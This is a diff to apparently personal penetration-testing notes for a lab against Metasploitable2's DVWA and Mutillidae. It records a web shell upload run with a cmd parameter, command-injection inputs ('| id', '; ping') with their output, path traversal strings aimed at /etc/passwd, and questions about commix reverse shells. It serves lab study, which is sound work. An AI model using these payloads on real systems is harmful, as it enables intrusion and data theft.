@@ -575,6 +575,50 @@ Command conventions, placeholders and output file naming are in [🧭 phase-walk
 showhints|s:1:"1";hints-enabled|s:27:"Enabled (1 - 5cr1pt K1dd1e)";security-level|s:1:"0";loggedin|s:4:"True";logged_in_user|s:30:"uid=33(www-data) gid=33(www-data) groups=33(www-data) ";logged_in_usersignature|s:5:"des ";uid|s:2:"19";is_admin|N;
 ```
 
+#### `WSTG-BUSL-08 · WSTG-BUSL-09` · `File upload at DWVA`
+
+- **Related questions:** `Qxx`
+- **URL / parameter:** `http://meta2/dvwa/hackable/uploads/shell.php.jpg?cmd=id`
+- **Type and technique:** `File upload`
+- **Evidence:** `uid=33(www-data) gid=33(www-data) groups=33(www-data)`
+- **Flag / value:** `Command injection`
+
+#### `WSTG-BUSL-08 · WSTG-BUSL-09` · `OS command injection`
+
+- **Related questions:** `Qxx`
+- **URL / parameter:** `
+    - `http://meta2/mutillidae/index.php?page=dns-lookup.php`
+        - target_host: `| id`
+- **Type and technique:** `OS Command injection`
+- **Evidence:** `uid=33(www-data) gid=33(www-data) groups=33(www-data)`
+
+#### `WSTG-BUSL-08 · WSTG-BUSL-09` · `OS command injection`
+
+- **Related questions:** `Qxx`
+- **URL / parameter:** `
+    - `http://meta2/mutillidae/index.php?page=dns-lookup.php`
+        - target_host: `; ping -c 10 127.0.0.1`
+- **Type and technique:** `OS Command injection`
+- **Impact:** execution confirmation
+- **Evidence:**
+```
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.049 ms
+64 bytes from 127.0.0.1: icmp_seq=2 ttl=64 time=0.084 ms
+64 bytes from 127.0.0.1: icmp_seq=3 ttl=64 time=0.064 ms
+64 bytes from 127.0.0.1: icmp_seq=4 ttl=64 time=0.075 ms
+64 bytes from 127.0.0.1: icmp_seq=5 ttl=64 time=0.066 ms
+64 bytes from 127.0.0.1: icmp_seq=6 ttl=64 time=0.066 ms
+64 bytes from 127.0.0.1: icmp_seq=7 ttl=64 time=0.070 ms
+64 bytes from 127.0.0.1: icmp_seq=8 ttl=64 time=0.101 ms
+64 bytes from 127.0.0.1: icmp_seq=9 ttl=64 time=0.035 ms
+64 bytes from 127.0.0.1: icmp_seq=10 ttl=64 time=0.069 ms
+
+--- 127.0.0.1 ping statistics ---
+10 packets transmitted, 10 received, 0% packet loss, time 9195ms
+rtt min/avg/max/mdev = 0.035/0.067/0.101/0.020 ms
+```
+
 #### `<WSTG-ID>` · `<Finding title>`
 
 - **Related questions:** `Qxx`
@@ -637,6 +681,22 @@ showhints|s:1:"1";hints-enabled|s:27:"Enabled (1 - 5cr1pt K1dd1e)";security-leve
 - Block B. No, reduce. We don't wan't curl. It's way faster with BS.    
     - In case path traversal first attempt doesn't work, remember further techniques (like double encoding and url encoding) and check other differences (status and size)
 - Block D. **Really interesting**: raw data exfiltration. Which would be the main files to inspect here?
+- When finding source code files, how to download raw, source code instead of its execution?
+- Check extension output when saving result from exiftool
+- What's the best utility of commix? 
+    - From all options (reverse or bind connection, os shell), what should I select? 
+    - Is the key of commix executing commands through the shell directly on the victim's system?
+- **Important**: Create flow diagram for the simplest overview possible
+    - Main points and sub branching for each
+    - Separate each main category so it gives the full, clarified overview. For example, at the top: Path traversal, Command injection, File upload. From each, items belonging to each category should unfold. And this would be recursive. Same for each item inside. And so on
+    - It should be easily readable
+    - Example
+    ```
+    Path traversal
+        - Try ../../../etc/passwd
+        - If not, try ..%2f..%2f..%2fetc%2fpasswd
+        - If not, ...
+    ```
 
 ***
 
